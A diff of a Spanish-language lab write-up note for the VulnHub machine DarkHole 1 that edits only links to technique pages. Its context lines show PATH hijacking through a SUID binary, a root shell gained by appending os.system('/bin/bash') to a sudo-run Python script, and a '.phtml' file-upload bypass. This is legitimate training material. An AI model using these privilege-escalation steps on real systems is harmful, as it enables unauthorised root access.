@@ -34,7 +34,7 @@ Máquina **DarkHole 1** de VulnHub (Linux, Fácil). Cadena **web → root**: un 
 
 ## Lateral — SUID PATH hijacking
 
-> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (SUID) · [[PATH hijacking]]
+> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (SUID)
 >
 > 1. `find / -perm -4000` → `/home/john/toto` (SUID de `john`) llama `id` por **ruta relativa**.
 > 2. `echo -e '#!/bin/bash\nbash' > /tmp/id; chmod 777 /tmp/id; export PATH=/tmp:$PATH; /home/john/toto` → shell `john`.
@@ -44,7 +44,7 @@ Máquina **DarkHole 1** de VulnHub (Linux, Fácil). Cadena **web → root**: un 
 
 ## Root — sudo python editable
 
-> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (sudo) · [[Sudo - script editable como root]]
+> **Técnica:** [[Enumeración de privesc Linux - matriz de referencia]] (sudo)
 >
 > 1. `sudo -l` → `john` corre `/usr/bin/python3 /home/john/file.py` como root; `file.py` es **editable**.
 > 2. `echo 'import os; os.system("/bin/bash")' >> file.py; sudo -u root python3 /home/john/file.py`.
@@ -54,7 +54,7 @@ Máquina **DarkHole 1** de VulnHub (Linux, Fácil). Cadena **web → root**: un 
 
 ## Qué me llevo
 
-- [ ] Técnicas que alimenta este box → [[Control de acceso - IDOR]] · [[PATH hijacking]] · [[File upload bypass - matriz de referencia]] (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnhub-darkhole1`)
+- [ ] Técnicas que alimenta este box → [[Control de acceso - IDOR]] · [[Enumeración de privesc Linux - matriz de referencia]] · [[File upload bypass - matriz de referencia]] (`probado:` → fecha real **solo si lo corrí**, `contexto: vulnhub-darkhole1`)
 - [ ] Candidato a fila de matriz (`[[File upload bypass - matriz de referencia]]`): **`.phtml`** como extensión ejecutable alterna cuando `.php` está bloqueado.
 - [ ] Candidato a fila de matriz (`[[Enumeración de privesc Linux - matriz de referencia]]`): **sudo sobre script editable** (patrón recurrente, comparte con [[@vulnhub-corrosion2]] module hijack).
 
